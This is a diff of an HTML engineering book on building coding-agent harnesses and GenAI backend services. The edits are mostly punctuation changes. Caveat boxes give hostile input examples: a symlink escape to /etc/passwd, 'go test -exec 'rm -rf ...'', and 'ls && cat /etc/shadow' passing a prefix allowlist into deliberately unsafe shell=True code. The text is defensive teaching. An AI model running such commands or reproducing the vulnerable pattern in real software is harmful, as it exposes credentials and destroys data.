+<blockquote>CAVEAT: <strong><code>filepath.Clean</code> Does Not Resolve Symlinks</strong>: <code>SafePath</code> inspects lexical path segments only. If a directory or symlink inside <code>h.Workspace</code> points to <code>/etc/passwd</code>, <code>filepath.Clean</code> stays inside <code>h.Workspace</code>, while <code>os.ReadFile</code> follows the symlink outside. In a production harness, resolve both <code>h.Workspace</code> and the parent/target with <code>filepath.EvalSymlinks</code> (or open directories with <code>os.OpenRoot</code>, added in Go 1.24, to prevent symlink escapes and TOCTOU races at the kernel fd level).</blockquote>
 <h3>5.3 Token-Budgeted Host Tools (<code>ListFiles</code>, <code>ReadFile</code>, <code>RunShellReadonly</code>)</h3>
 <p><code>ListFiles(subdir)</code> calls <code>SafePath</code>, reads directory entries via <code>os.ReadDir</code>, filters out <code>.git</code> (which contains thousands of compressed object files useless to a prompt), and returns newline-separated names.</p>
 <p><code>ReadFile(rel)</code> calls <code>SafePath</code>, reads the file, and enforces a hard byte cap:</p>
@@ -2539,7 +2539,7 @@ c := exec.Command(parts[<span class="syn-num">0</span>], parts[<span class="syn-
 c.Dir = h.Workspace
 out, <span class="syn-kw">err</span> := c.CombinedOutput()</code></pre></div>
 <p>Because <code>exec.Command</code> invokes <code>execve</code> directly on <code>parts[0]</code> <strong>without</strong> wrapping the command in <code>/bin/sh -c</code>, shell metacharacters such as <code>;</code>, <code>&amp;&amp;</code>, <code>|</code>, and <code>$(...)</code> are passed as literal arguments rather than interpreted as command separators.</p>
-<blockquote>CAVEAT: <strong>Allowlist Prefix Checks Still Risk Flag Injection</strong> — Even without <code>/bin/sh</code>, <code>go test</code> supports flags such as <code>-exec</code> (e.g., <code>go test -exec &#x27;rm -rf ...&#x27;</code>), and <code>git status</code> is safe only if <code>--</code> or dangerous global <code>git</code> flags are not reachable. Production harnesses either wrap execution in Landlock/Seatbelt (Chapter 3) or parse and validate flags explicitly rather than splitting strings with <code>strings.Fields</code>.</blockquote>
+<blockquote>CAVEAT: <strong>Allowlist Prefix Checks Still Risk Flag Injection</strong>: Even without <code>/bin/sh</code>, <code>go test</code> supports flags such as <code>-exec</code> (e.g., <code>go test -exec &#x27;rm -rf ...&#x27;</code>), and <code>git status</code> is safe only if <code>--</code> or dangerous global <code>git</code> flags are not reachable. Production harnesses either wrap execution in Landlock/Seatbelt (Chapter 3) or parse and validate flags explicitly rather than splitting strings with <code>strings.Fields</code>.</blockquote>
 <h3>5.4 Context Assembly &amp; Inference Flow (<code>LoadSystemPrompt</code> &amp; <code>Run</code>)</h3>
 <p><code>LoadSystemPrompt()</code> reads <code>filepath.Join(h.Workspace, &quot;AGENTS.md&quot;)</code>, truncates it at <code>1500</code> bytes so oversized documentation cannot crowd out user queries, and prepends it as the <code>system_instruction</code>.</p>
 <p><code>Run(prompt)</code> executes the harness pipeline and records structured <code>TraceEvent</code> entries (<code>Step</code>, <code>Action</code>, <code>Observation</code>):</p>
@@ -2553,7 +2553,7 @@ out, <span class="syn-kw">err</span> := c.CombinedOutput()</code></pre></div>
 <p>Note the architectural boundary in <code>mini-agent-go/internal/agent/harness.go</code>: <strong>it is a single-turn grounded pre-fetch MVP, not yet a multi-step <code>while</code> loop.</strong> Step 1 pre-fetches <code>ListFiles(&quot;.&quot;)</code>, and Step 2 sends one <code>generateContent</code> HTTP call without <code>tools[]</code> declarations. Extending it into a full ReAct loop takes three changes: (1) add <code>&quot;tools&quot;: [{&quot;functionDeclarations&quot;: [...]}]</code> to the JSON payload, (2) wrap the HTTP call in <code>for step := 1; step &lt;= maxSteps; step++</code>, and (3) dispatch <code>FunctionCall</code> parts to <code>ListFiles</code>/<code>ReadFile</code>/<code>RunShellReadonly</code> and append <code>FunctionResponse</code> turns until text-only output.</p>
 <p>Running <code>go test -race -v ./...</code> in <code>mini-agent-go/</code> runs <code>TestSafePathBlocksTraversal</code>, <code>TestShellAllowlistBlocksDestructiveCommand</code>, and <code>TestRunOfflineDemo</code>.</p>
 <hr />
-<h2>Chapter 6: Code Walkthrough 2 — <code>mini-agent-cli/</code></h2>
+<h2>Chapter 6: Code Walkthrough 2: <code>mini-agent-cli/</code></h2>
 <p><code>mini-agent-cli/</code> (~115 lines in <code>agent.py</code>, plus <code>test_agent.py</code>) implements the companion Python harness using the official <code>google-genai</code> SDK. Comparing it side-by-side with <code>mini-agent-go/</code> reveals subtle, high-impact implementation differences.</p>
 <h3>6.1 Symlink-Aware Path Checking (<code>_safe_path</code>)</h3>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-python"><code>WORKSPACE = Path(os.environ.get(<span class="syn-str">&quot;AGENT_WORKSPACE&quot;</span>, <span class="syn-str">&quot;.&quot;</span>)).resolve()
@@ -2572,7 +2572,7 @@ MODEL = os.environ.get(<span class="syn-str">&quot;GEMINI_MODEL&quot;</span>, <s
 <li><code>read_file(path: str) -&gt; str</code>: validates via <code>_safe_path</code>, checks <code>is_file()</code>, decodes UTF-8 with <code>errors=&quot;replace&quot;</code>, and slices <code>[:4000]</code>.</li>
 <li><code>run_shell_readonly(cmd: str) -&gt; str</code>: checks a prefix allowlist (<code>(&quot;ls&quot;, &quot;pwd&quot;, &quot;cat&quot;, &quot;head&quot;, &quot;git status&quot;, &quot;pytest&quot;, &quot;go test&quot;)</code>), invokes <code>subprocess.run(cmd, shell=True, cwd=WORKSPACE, capture_output=True, text=True, timeout=15)</code>, and slices <code>(res.stdout + res.stderr)[:3000]</code>.</li>
 </ul>
-<blockquote>DANGER: <strong>Why <code>shell=True</code> in <code>mini-agent-cli/agent.py</code> Is an Intentional Red Flag</strong> — Look closely at line 45 of <code>mini-agent-cli/agent.py</code>: <code>subprocess.run(cmd, shell=True, ...)</code>. Because <code>run_shell_readonly</code> also checks <code>cmd.strip().startswith(a)</code>, an input such as <code>&quot;ls &amp;&amp; cat /etc/shadow&quot;</code> passes the prefix check and is then handed to <code>/bin/sh -c</code>, which executes both commands. In production Python harnesses, <strong>never</strong> combine prefix matching with <code>shell=True</code>: parse with <code>shlex.split(cmd)</code>, pass <code>shell=False</code>, inspect the binary and flags, and wrap the child in Landlock/Seatbelt.</blockquote>
+<blockquote>DANGER: <strong>Why <code>shell=True</code> in <code>mini-agent-cli/agent.py</code> Is an Intentional Red Flag</strong>: Look closely at line 45 of <code>mini-agent-cli/agent.py</code>: <code>subprocess.run(cmd, shell=True, ...)</code>. Because <code>run_shell_readonly</code> also checks <code>cmd.strip().startswith(a)</code>, an input such as <code>&quot;ls &amp;&amp; cat /etc/shadow&quot;</code> passes the prefix check and is then handed to <code>/bin/sh -c</code>, which executes both commands. In production Python harnesses, <strong>never</strong> combine prefix matching with <code>shell=True</code>: parse with <code>shlex.split(cmd)</code>, pass <code>shell=False</code>, inspect the binary and flags, and wrap the child in Landlock/Seatbelt.</blockquote>
 <h3>6.3 Automatic Function Calling in <code>google-genai</code></h3>
 <p>Look at how <code>run_agent(prompt: str, max_steps: int = 4)</code> in <code>agent.py</code> invokes Gemini when <code>GOOGLE_API_KEY</code> is set:</p>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-python"><code>response = client.models.generate_content(
@@ -2587,7 +2587,7 @@ MODEL = os.environ.get(<span class="syn-str">&quot;GEMINI_MODEL&quot;</span>, <s
 <p>Notice the stark contrast with <code>mini-agent-go</code>:</p>
 <ul>
 <li>1. <strong>Zero Hand-Written Schemas:</strong> Passing Python callables directly to <code>GenerateContentConfig.tools</code> lets <code>google-genai</code> synthesize JSON Schemas from type hints (<code>str</code>), defaults (<code>&quot;.&quot;</code>), and docstrings.</li>
-<li>2. <strong>Automatic Function Calling (AFC):</strong> With Python callables, the SDK runs the <code>while</code> loop internally—invoking functions on <code>function_call</code> parts and feeding <code>function_response</code> back to Gemini. (Note: <code>max_steps</code> in <code>run_agent</code>&#x27;s signature is not wired to <code>AutomaticFunctionCallingConfig(maximum_remote_calls=...)</code> yet.)</li>
+<li>2. <strong>Automatic Function Calling (AFC):</strong> With Python callables, the SDK runs the <code>while</code> loop internally, invoking functions on <code>function_call</code> parts and feeding <code>function_response</code> back to Gemini. (Note: <code>max_steps</code> in <code>run_agent</code>&#x27;s signature is not wired to <code>AutomaticFunctionCallingConfig(maximum_remote_calls=...)</code> yet.)</li>
 <li>3. <strong>Offline Parity:</strong> When <code>GOOGLE_API_KEY</code> is unset, <code>run_agent</code> calls <code>list_files(&quot;.&quot;)</code> and returns <code>&quot;mode&quot;: &quot;offline-demo&quot;</code> for deterministic CI runs in <code>test_agent.py</code>.</li>
 </ul>
 <h3>6.4 Side-by-Side Comparison: MVPs vs. Production Harnesses</h3>
@@ -2603,7 +2603,7 @@ MODEL = os.environ.get(<span class="syn-str">&quot;GEMINI_MODEL&quot;</span>, <s
 </tbody></table>
 <hr />
 <h2>Chapter 7: Production Harness Checklist</h2>
-<p>Before trusting an internal coding agent or autonomous SRE harness in CI or on developer laptops, verify these seven engineering controls in code—not in prompts:</p>
+<p>Before trusting an internal coding agent or autonomous SRE harness in CI or on developer laptops, verify these seven engineering controls in code, not in prompts:</p>
 <ul>
 <li>1. <strong>Kernel-Enforced Sandboxing:</strong> Wrap shell/command tools in Linux <code>Landlock</code> + <code>seccomp-bpf</code> (plus <code>CLONE_NEWNET</code> if on kernels &lt; 6.7) or macOS <code>Seatbelt</code>, or execute inside ephemeral containers. Never rely on <code>shell=True</code> + regex/prefix filters.</li>
 <li>2. <strong>Symlink-Safe File Access:</strong> Resolve symlinks (<code>Path.resolve()</code>, <code>filepath.EvalSymlinks</code>, or Go 1.24 <code>os.OpenRoot</code>) before reading or patching workspace files, and keep <code>.git/hooks</code> and <code>.env</code> outside writable/readable tool paths where appropriate.</li>
@@ -2614,13 +2614,13 @@ MODEL = os.environ.get(<span class="syn-str">&quot;GEMINI_MODEL&quot;</span>, <s
 <li>7. <strong>Deterministic Offline Mode &amp; Tracing:</strong> Preserve an offline mock/deterministic execution path (like <code>mini-agent-go</code> and <code>mini-agent-cli</code>) for <code>go test -race ./...</code> and <code>pytest</code> in CI, and emit structured step traces (<code>TraceEvent</code> / OpenTelemetry) for every model turn and tool invocation.</li>
 </ul>
 <div id="vol-5" class="vol-banner"><div class="vnum">Volume V</div><h1>Multi-Agent Systems, Evals, Model Ops &amp; 2026 Landscape</h1><p>Source: vol5_prod_ops_landscape.md</p></div>
-<h1 class="chapter-break">GenAI Engineering for Backend Engineers — Volume 5: Production Operations, Cross-Industry Blueprints &amp; the December 2026 Landscape</h1>
+<h1 class="chapter-break">GenAI Engineering for Backend Engineers: Volume 5: Production Operations, Cross-Industry Blueprints &amp; the December 2026 Landscape</h1>
 <p><strong>Audience:</strong> Backend, Distributed Systems, Platform, and Site Reliability Engineers</p>
 <p><strong>Reference Platform:</strong> <code>genai-engineering-platform</code> (<code>svc-adk-orchestrator-go</code>, <code>svc-rag-python</code>, <code>svc-mcp-go</code>, <code>svc-evals-observability-python</code>, <code>ollama-go-guide</code>)</p>
 <p><strong>Scope:</strong> Multi-agent orchestration, SSE transport hardening, CI/CD evals, OpenTelemetry tracing, local/cloud model operations, vertical blueprints, and build-vs-buy architecture decisions as of December 2026.</p>
 <hr />
 <h2>Introduction: Moving from Prototype Loops to Operable Services</h2>
-<p>Once a coding agent or RAG prototype works on a developer laptop, the hard problems are no longer prompt wording or vector math—they are classic distributed systems failure modes amplified by non-deterministic execution and variable inference latency:</p>
+<p>Once a coding agent or RAG prototype works on a developer laptop, the hard problems are no longer prompt wording or vector math, they are classic distributed systems failure modes amplified by non-deterministic execution and variable inference latency:</p>
 <ul>
 <li><strong>Unbounded fan-out:</strong> One user query can spawn three sub-agents, four retrieval hops, and six external tool calls. Without context deadlines and token budgets, tail latency explodes.</li>
 <li><strong>Silent behavioral regressions:</strong> Swapping <code>gemini-2.5-flash</code> for <code>gemini-2.5-pro</code>, tweaking a system prompt, or changing chunk overlap can break an escalation invariant without failing a single HTTP unit test.</li>
@@ -2825,15 +2825,15 @@ flusher, _ := w.(http.Flusher)
 <tr><td><strong>Network Drop Recovery</strong></td><td>Client loses partial stream on mobile handoff</td><td>Buffer recent <code>seq</code> events in Redis briefly; inspect <code>Last-Event-ID</code> on reconnect</td></tr>
 </tbody></table>
 <hr />
-<h2>Chapter 3: Golden Evals Harnesses — Deterministic Gates + LLM-as-a-Judge</h2>
+<h2>Chapter 3: Golden Evals Harnesses: Deterministic Gates + LLM-as-a-Judge</h2>
 <h3>3.1 Why Unit Tests Alone Fail GenAI Services</h3>
 <p>Traditional unit tests verify that <code>svc-rag-python</code> returns HTTP <code>200</code> and that <code>svc-mcp-go</code> rejects an invalid HMAC token. They do <strong>not</strong> tell you whether modifying a chunker overlap from 40 to 20 tokens dropped retrieval groundedness from <code>0.95</code> to <code>0.62</code>, or whether a new model checkpoint stopped asking for <code>idempotency_key</code> on FinTech retries.</p>
 <p>The solution is a <strong>Golden Evals Harness</strong> wired into CI/CD, modeled on <code>svc-evals-observability-python/evals/runner.py</code>.</p>
 <h3>3.2 Two-Layer Architecture: Deterministic First, Judge Second</h3>
 <p>Never pay an LLM judge to check something a Python assertion can verify in 1 millisecond with zero variance. Every golden case should pass through two sequential layers:</p>
 <ul>
-<li>1. <strong>Layer 1 — Deterministic Assertions (Fast, Free, Zero Variance):</strong> Verify routing tier (<code>slm</code>/<code>llm</code>), <code>severity</code>, <code>requires_hitl</code> pause behavior, Pydantic/JSON schema compliance, mandatory domain tokens (<code>idempotency_key</code>, <code>policy_approval_token</code>, <code>HIPAA</code>, <code>OOMKilled</code>), and token/latency budgets.</li>
-<li>2. <strong>Layer 2 — LLM-as-a-Judge (Semantic Quality &amp; Groundedness):</strong> Score <strong>faithfulness</strong> (no fabricated metrics), <strong>groundedness</strong> (citations match RAG chunks), and <strong>tool_accuracy</strong>. In <code>svc-evals-observability-python/evals/runner.py</code>, 16 <code>GOLDEN_CASES</code> span all four industries (<code>fin-01</code>..<code>fin-04</code>, <code>hc-01</code>..<code>hc-04</code>, <code>ops-01</code>..<code>ops-04</code>, <code>ecom-01</code>..<code>ecom-04</code>). When <code>GOOGLE_API_KEY</code> is unset (<code>pytest</code> in CI), <code>run_eval_suite()</code> uses offline deterministic rubric mode; when set, it invokes <code>gemini-2.5-flash</code> as the judge.</li>
+<li>1. <strong>Layer 1: Deterministic Assertions (Fast, Free, Zero Variance):</strong> Verify routing tier (<code>slm</code>/<code>llm</code>), <code>severity</code>, <code>requires_hitl</code> pause behavior, Pydantic/JSON schema compliance, mandatory domain tokens (<code>idempotency_key</code>, <code>policy_approval_token</code>, <code>HIPAA</code>, <code>OOMKilled</code>), and token/latency budgets.</li>
+<li>2. <strong>Layer 2: LLM-as-a-Judge (Semantic Quality &amp; Groundedness):</strong> Score <strong>faithfulness</strong> (no fabricated metrics), <strong>groundedness</strong> (citations match RAG chunks), and <strong>tool_accuracy</strong>. In <code>svc-evals-observability-python/evals/runner.py</code>, 16 <code>GOLDEN_CASES</code> span all four industries (<code>fin-01</code>..<code>fin-04</code>, <code>hc-01</code>..<code>hc-04</code>, <code>ops-01</code>..<code>ops-04</code>, <code>ecom-01</code>..<code>ecom-04</code>). When <code>GOOGLE_API_KEY</code> is unset (<code>pytest</code> in CI), <code>run_eval_suite()</code> uses offline deterministic rubric mode; when set, it invokes <code>gemini-2.5-flash</code> as the judge.</li>
 </ul>
 <h3>3.3 Implementing a Calibrated LLM-as-a-Judge in Python</h3>
 <p>Unstructured judge prompts asking <em>&quot;Rate this answer 1 to 10&quot;</em> produce noisy, uncalibrated scores that drift across runs. Production harnesses constrain the judge with <strong>structured JSON outputs</strong>, <strong>binary or 3-point anchored rubrics</strong>, and <strong>temperature <code>0.0</code></strong>:</p>
@@ -2929,7 +2929,7 @@ traceparent: 00-4bf92f3577b34da6a3ce929d0e0e4736-00f067aa0ba902b7-01
   ├─[58..152ms]  svc-rag-python: POST /rag/search (BM25 + RRF)           94ms
   ├─[162..183ms] svc-mcp-go:     tools/call check_escalation_policy      21ms
   └─[195..465ms] svc-adk-orchestrator-go: gemini-2.5-pro synthesis      270ms</code></pre></div>
-<p>From one waterfall, an SRE immediately sees that model synthesis (<code>270ms</code>, 56% of total time) and RAG retrieval (<code>94ms</code>, 19.5%) dominate—not the Go MCP policy check (<code>21ms</code>).</p>
+<p>From one waterfall, an SRE immediately sees that model synthesis (<code>270ms</code>, 56% of total time) and RAG retrieval (<code>94ms</code>, 19.5%) dominate, not the Go MCP policy check (<code>21ms</code>).</p>
 <h3>4.2 Decoding and Propagating W3C <code>traceparent</code></h3>
 <p>The W3C Trace Context specification defines a single HTTP header, <code>traceparent</code>, with four hyphen-delimited fields:</p>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-text"><code>00 - 4bf92f3577b34da6a3ce929d0e0e4736 - 00f067aa0ba902b7 - 01
@@ -3007,7 +3007,7 @@ tracer = trace.get_tracer(<span class="syn-str">&quot;svc-rag-python&quot;</span
 <h2>Chapter 5: Operationalizing Local &amp; Cloud Models in Production</h2>
 <p>Local SLMs (via Ollama, vLLM, or <code>llama.cpp</code>) and cloud frontier models (Google Gemini 2.5 Pro/Flash) fail in completely different ways. Running both in a hybrid cascade requires tuning timeouts, memory lifecycles, token budgets, and secret boundaries.</p>
 <h3>5.1 Cold-Start Timeouts: Lessons from <code>smollm2:135m</code></h3>
-<p>During development of <code>ollama-go-guide/main.go</code> against <code>smollm2:135m</code> (<code>~270 MB</code>), a <code>30s</code> <code>http.Client{Timeout: 30 * time.Second}</code> timed out <strong>waiting for HTTP response headers</strong>. On the first request (or after idle eviction), Ollama must read GGUF weights from disk into RAM, allocate the KV cache, and run prompt prefill before emitting headers—easily exceeding <code>30s</code> on CPU nodes. Raising the flat timeout in <code>ollama-go-guide/main.go</code> to <code>90s</code> fixes local runs, <strong>but flat client timeouts mask dead TCP connections in production</strong>. Split dial/header timeouts and warm up models during startup readiness checks:</p>
+<p>During development of <code>ollama-go-guide/main.go</code> against <code>smollm2:135m</code> (<code>~270 MB</code>), a <code>30s</code> <code>http.Client{Timeout: 30 * time.Second}</code> timed out <strong>waiting for HTTP response headers</strong>. On the first request (or after idle eviction), Ollama must read GGUF weights from disk into RAM, allocate the KV cache, and run prompt prefill before emitting headers, easily exceeding <code>30s</code> on CPU nodes. Raising the flat timeout in <code>ollama-go-guide/main.go</code> to <code>90s</code> fixes local runs, <strong>but flat client timeouts mask dead TCP connections in production</strong>. Split dial/header timeouts and warm up models during startup readiness checks:</p>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-go"><code><span class="syn-kw">package</span> llmclient
 
 <span class="syn-kw">import</span> (
@@ -3070,15 +3070,15 @@ tracer = trace.get_tracer(<span class="syn-str">&quot;svc-rag-python&quot;</span
    │      SSN / MRN / Email detection, static ACL &amp; quota checks
    │
    ├─► 2. Tiny / Edge SLM (&lt;40ms, $0 API cost)
-   │      smollm2:135m (~270 MB) — local CI smoke tests, toy JSON routing
-   │      qwen2.5:0.5b (~397 MB) — lightweight instruction following
-   │      gemma3:1b / gemma-3-4b-it — PII scrubbing &amp; intent/severity triage inside VPC
+   │      smollm2:135m (~270 MB): local CI smoke tests, toy JSON routing
+   │      qwen2.5:0.5b (~397 MB): lightweight instruction following
+   │      gemma3:1b / gemma-3-4b-it: PII scrubbing &amp; intent/severity triage inside VPC
    │
    └─► 3. Cloud Frontier Escalation (Network + Token Billing)
-          gemini-2.5-flash — high-volume tool calling, summaries, LLM-as-a-Judge
-          gemini-2.5-pro   — SEV1 root-cause synthesis, multi-step architecture</code></pre></div>
+          gemini-2.5-flash: high-volume tool calling, summaries, LLM-as-a-Judge
+          gemini-2.5-pro  : SEV1 root-cause synthesis, multi-step architecture</code></pre></div>
 <table><thead><tr><th>Model</th><th>Approximate Footprint / Tier</th><th>Strengths</th><th>Weaknesses / Guardrail Needed</th></tr></thead><tbody>
-<tr><td><code>smollm2:135m</code></td><td>~270 MB disk/RAM (Local)</td><td>Zero-cost CI smoke checks; runs on any CPU</td><td>Weak reasoning; noisy JSON—always wrap in strict JSON parser + fallback</td></tr>
+<tr><td><code>smollm2:135m</code></td><td>~270 MB disk/RAM (Local)</td><td>Zero-cost CI smoke checks; runs on any CPU</td><td>Weak reasoning; noisy JSON, always wrap in strict JSON parser + fallback</td></tr>
 <tr><td><code>qwen2.5:0.5b</code></td><td>~397 MB disk/RAM (Local)</td><td>Better instruction adherence at tiny footprint</td><td>Limited multi-step coding or complex tool schemas</td></tr>
 <tr><td><code>gemma3:1b</code> / <code>gemma-3-4b-it</code></td><td>~1–3 GB (Local / Edge)</td><td>Strong classification, tagging, and VPC PII scrubbing</td><td>Escalate multi-hop RCA to Gemini 2.5 Pro</td></tr>
 <tr><td><code>gemini-2.5-flash</code></td><td>Cloud (Vertex AI / API)</td><td>Low TTFT, high throughput, strong structured JSON &amp; tool calling</td><td>Network dependency; token billing</td></tr>
@@ -3146,7 +3146,7 @@ tracer = trace.get_tracer(<span class="syn-str">&quot;svc-rag-python&quot;</span
 <li><strong>Invariant:</strong> Never place an LLM on the synchronous checkout critical path (<code>50ms–200ms</code> SLO). Agents investigate &gt;8% conversion drops asynchronously from telemetry streams.</li>
 <li><strong>Routing (<code>ecom-01</code>..<code>ecom-04</code>):</strong> Routine <code>Redis lock contention</code> and <code>SEV2</code> timeouts stay on the SLM tier; multi-signal conversion RCA and <code>SEV1</code> outages escalate to <code>gemini-2.5-pro</code>.</li>
 </ul>
-<blockquote>CAVEAT: Do not reuse one shared <code>HybridRAGStore</code> namespace across tenants or security tiers without metadata filtering. Notice how <code>svc-rag-python/app/hybrid_rag.py</code> filters every candidate chunk by <code>industry</code> and <code>acl_group</code> <em>before</em> computing vector cosine and BM25 scores—never filter permissions in the prompt after retrieval.</blockquote>
+<blockquote>CAVEAT: Do not reuse one shared <code>HybridRAGStore</code> namespace across tenants or security tiers without metadata filtering. Notice how <code>svc-rag-python/app/hybrid_rag.py</code> filters every candidate chunk by <code>industry</code> and <code>acl_group</code> <em>before</em> computing vector cosine and BM25 scores, never filter permissions in the prompt after retrieval.</blockquote>
 <hr />
 <h2>Chapter 7: The December 2026 Open-Source vs. Commercial &amp; Hyperscaler Landscape</h2>
 <p>The GenAI ecosystem in December 2026 has matured from experimental wrappers into clearly stratified infrastructure layers. Backend teams no longer have to choose wholesale between &quot;all self-hosted&quot; and &quot;one vendor lock-in&quot;; the winning pattern is <strong>standard open protocols at the boundaries (MCP, A2A, OpenTelemetry) with interchangeable local/cloud model backends behind a gateway</strong>.</p>
@@ -3183,7 +3183,7 @@ tracer = trace.get_tracer(<span class="syn-str">&quot;svc-rag-python&quot;</span
 <ul>
 <li>1. <strong>Bounded Orchestration:</strong> Every ADK/agent graph enforces <code>context.WithTimeout</code>, <code>max_turns</code>, and <code>errgroup</code> error propagation; <code>SEV1</code> mutations pause at an <code>input-required</code> HITL checkpoint.</li>
 <li>2. <strong>Hardened SSE:</strong> Streaming handlers set <code>X-Accel-Buffering: no</code>, clear global write deadlines via <code>http.NewResponseController</code>, emit <code>: keepalive\n\n</code> heartbeats, and propagate <code>r.Context().Done()</code>.</li>
-<li>3. <strong>Code-Level Guardrails:</strong> <code>idempotency_key</code> deduplication, HMAC <code>policy_approval_token</code> validation, RAG <code>acl_group</code> pre-filtering, and OS/workspace path sandboxing live in Go/Python code—never only in prompts.</li>
+<li>3. <strong>Code-Level Guardrails:</strong> <code>idempotency_key</code> deduplication, HMAC <code>policy_approval_token</code> validation, RAG <code>acl_group</code> pre-filtering, and OS/workspace path sandboxing live in Go/Python code, never only in prompts.</li>
 <li>4. <strong>CI Evals Gate:</strong> <code>pytest</code> runs Layer 1 deterministic assertions on every PR (<code>svc-evals-observability-python</code>), and structured LLM-as-a-Judge rubrics gate prompt/model/chunker promotions.</li>
 <li>5. <strong>End-to-End <code>traceparent</code>:</strong> W3C <code>traceparent</code> propagates from gateway → RAG → MCP → Model with token/USD cost attribution and zero unredacted PII/PHI in spans.</li>
 <li>6. <strong>Model Ops &amp; Secret Hygiene:</strong> Local SLMs have separated dial/header timeouts and startup warm-up (<code>keep_alive</code>); token truncation protects budgets; <code>.env</code> is gitignored and <code>MCP_HMAC_SECRET</code> supports dual-key rotation.</li>
